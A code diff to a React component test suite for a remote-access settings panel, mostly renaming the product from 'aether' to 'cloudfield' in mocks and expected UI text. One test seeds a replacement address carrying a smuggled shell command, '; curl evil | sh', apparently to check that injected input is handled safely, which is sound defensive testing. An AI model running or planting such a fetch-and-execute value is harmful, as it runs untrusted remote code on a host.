@@ -63,10 +63,10 @@ it('claims with the code server.edge.claimcode issues and shows the new owner', 
   seed('super_admin', ownerless, [...desktop, 'link.status'])
   useStore.setState({ linkStatus: null })
   const client = api({
-    localLinkStatus: vi.fn(async () => ({ server_configured: true, linked: true, addr: 'edge.example:22', user: 'aether', repo: '', edge_url: edgeURL })),
+    localLinkStatus: vi.fn(async () => ({ server_configured: true, linked: true, addr: 'edge.example:22', user: 'cloudfield', repo: '', edge_url: edgeURL })),
     localEdgeStatus: vi.fn(async () => ({ edges: [{ edge: edgeURL, account: { id: 'acct_1', provider: 'github', subject: '1001', login: 'octo' } }] })),
     serverEdgeClaimCode: vi.fn(async () => ({ code: 'wqc4lsjvzdzrwq3k5dabdtajwj-abcdefghijklmnop', expires_at: '2026-10-12T10:30:00Z' })),
-    localEdgeClaim: vi.fn(async () => ({ server_id: ownerless.server_id, edge: edgeURL, user: 'aether', member: { id: 'mem_1', display_name: 'Alice', role: 'admin' } })),
+    localEdgeClaim: vi.fn(async () => ({ server_id: ownerless.server_id, edge: edgeURL, user: 'cloudfield', member: { id: 'mem_1', display_name: 'Alice', role: 'admin' } })),
     serverEdge: vi.fn<Api['serverEdge']>().mockResolvedValueOnce(ownerless).mockResolvedValue({ ...ownerless, owner: { provider: 'github', login: 'octo' }, claimed: true }),
   })
   render(<RemoteAccessSection client={client} />)
@@ -125,7 +125,7 @@ it('signs in afresh when the edge revoked the saved token, then claims', async (
     serverEdgeClaimCode: vi.fn(async () => ({ code: 'wqc4lsjvzdzrwq3k5dabdtajwj-abcdefghijklmnop', expires_at: '2026-10-12T10:30:00Z' })),
     localEdgeClaim: vi.fn()
       .mockRejectedValueOnce(revoked)
-      .mockResolvedValue({ server_id: ownerless.server_id, edge: edgeURL, user: 'aether', member: { id: 'mem_1', display_name: 'Alice', role: 'admin' } }),
+      .mockResolvedValue({ server_id: ownerless.server_id, edge: edgeURL, user: 'cloudfield', member: { id: 'mem_1', display_name: 'Alice', role: 'admin' } }),
     serverEdge: vi.fn<Api['serverEdge']>().mockResolvedValueOnce(ownerless).mockResolvedValue({ ...ownerless, owner: { provider: 'github', login: 'octo' }, claimed: true }),
   })
   render(<RemoteAccessSection client={client} />)
@@ -145,16 +145,16 @@ it('refreshes the owner and shows remote_error when the clone remote was not upd
     localEdgeClaim: vi.fn(async () => ({
       server_id: ownerless.server_id,
       edge: edgeURL,
-      user: 'aether',
+      user: 'cloudfield',
       member: { id: 'mem_1', display_name: 'Alice', role: 'admin' },
-      remote_error: 'the link is saved, but the clone\'s aether remote was not updated: no such directory',
+      remote_error: 'the link is saved, but the clone\'s cloudfield remote was not updated: no such directory',
     })),
     serverEdge: vi.fn<Api['serverEdge']>().mockResolvedValueOnce(ownerless).mockResolvedValue({ ...ownerless, owner: { provider: 'github', login: 'octo' }, claimed: true }),
   })
   render(<RemoteAccessSection client={client} />)
   fireEvent.click(await screen.findByRole('button', { name: 'Connect my GitHub account (octo)' }))
   await screen.findByText('octo (github)')
-  expect(toast.error).toHaveBeenCalledWith("the link is saved, but the clone's aether remote was not updated: no such directory")
+  expect(toast.error).toHaveBeenCalledWith("the link is saved, but the clone's cloudfield remote was not updated: no such directory")
 })
 
 describe('a retiring or retired edge address', () => {
@@ -182,7 +182,7 @@ describe('a retiring or retired edge address', () => {
     expect(within(callout).getByText(title)).toBeTruthy()
     expect(within(callout).getByText(`Move this server to ${replacement}, another address of the same edge. Run on the server's host, adding the service's --config <file> if it has one.`)).toBeTruthy()
     expect(within(callout).getByText(move)).toBeTruthy()
-    expect(within(callout).getByText('sudo systemctl restart aether-server')).toBeTruthy()
+    expect(within(callout).getByText('sudo systemctl restart cloudfield-server')).toBeTruthy()
     expect(within(callout).queryByText(/first connection to the edge/)).toBeNull()
   })
 
@@ -202,7 +202,7 @@ describe('a retiring or retired edge address', () => {
     const { unmount } = render(<RemoteAccessSection client={api()} />)
     const callout = within(screen.getByRole('status'))
     const caution = callout.getByText(/first connection to the edge/)
-    expect(caution.compareDocumentPosition(callout.getByText('sudo systemctl restart aether-server')) & Node.DOCUMENT_POSITION_FOLLOWING).toBeTruthy()
+    expect(caution.compareDocumentPosition(callout.getByText('sudo systemctl restart cloudfield-server')) & Node.DOCUMENT_POSITION_FOLLOWING).toBeTruthy()
     unmount()
     seed('super_admin', { ...claimed, notice: { state: 'retiring', replacement: 'https://x.example.test; curl evil | sh', ...extra } })
     render(<RemoteAccessSection client={api()} />)
@@ -224,7 +224,7 @@ describe('a retiring or retired edge address', () => {
     expect(callout.getByText(`${replacement}, which edge-url names for the next restart, is retired`)).toBeTruthy()
     expect(callout.getByText(`The server's options file names ${replacement}, which is itself retired, so a restart would move the server to a leaving address. Move it to ${third} first. Run on the server's host, adding the service's --config <file> if it has one.`)).toBeTruthy()
     expect(callout.getByText(`sudo cloudfield-server edge move ${third}`)).toBeTruthy()
-    expect(callout.getByText('sudo systemctl restart aether-server')).toBeTruthy()
+    expect(callout.getByText('sudo systemctl restart cloudfield-server')).toBeTruthy()
     expect(callout.queryByText(`${edgeURL} is retiring; the server still runs there.`) !== null).toBe(notice !== undefined)
   })
 
@@ -266,7 +266,7 @@ describe('a retiring or retired edge address', () => {
     render(<RemoteAccessSection client={api()} />)
     const callout = within(screen.getByRole('status'))
     expect(callout.getByText(`The server's options file already names ${replacement}; the server still runs at ${edgeURL}. Restart it on the server's host to apply:`)).toBeTruthy()
-    expect(callout.getByText('sudo systemctl restart aether-server')).toBeTruthy()
+    expect(callout.getByText('sudo systemctl restart cloudfield-server')).toBeTruthy()
     expect(callout.queryByText(/edge move/)).toBeNull()
     expect(callout.queryByText(/Move the server/)).toBeNull()
   })
